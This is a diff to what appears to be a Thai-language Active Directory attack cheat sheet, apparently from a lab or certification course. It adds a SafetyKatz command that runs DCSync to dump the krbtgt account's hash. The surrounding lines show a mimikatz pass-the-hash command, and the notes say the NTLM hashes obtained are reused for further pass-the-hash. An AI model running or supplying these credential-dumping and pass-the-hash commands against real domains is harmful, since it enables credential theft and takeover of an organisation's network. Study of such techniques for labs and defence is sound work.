@@ -44,6 +44,12 @@ mimikatz # sekurlsa::pth /user:svc_backup /domain:corp.local /ntlm:<hash> /run:p
 # แล้วเปิด powershell ใหม่จาก session นั้นมารัน dcsync อีกที
 ```
 
+**วิธีที่ 5: ใช้ SafetyKatz.exe**
+```
+SafetyKatz.exe "lsadump::dcsync /user:dcorp\krbtgt" "exit"
+```
+
+---
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
 
 - **NTLM hash** ของ user ที่ระบุ (เอาไปทำ Pass-the-Hash ต่อได้)
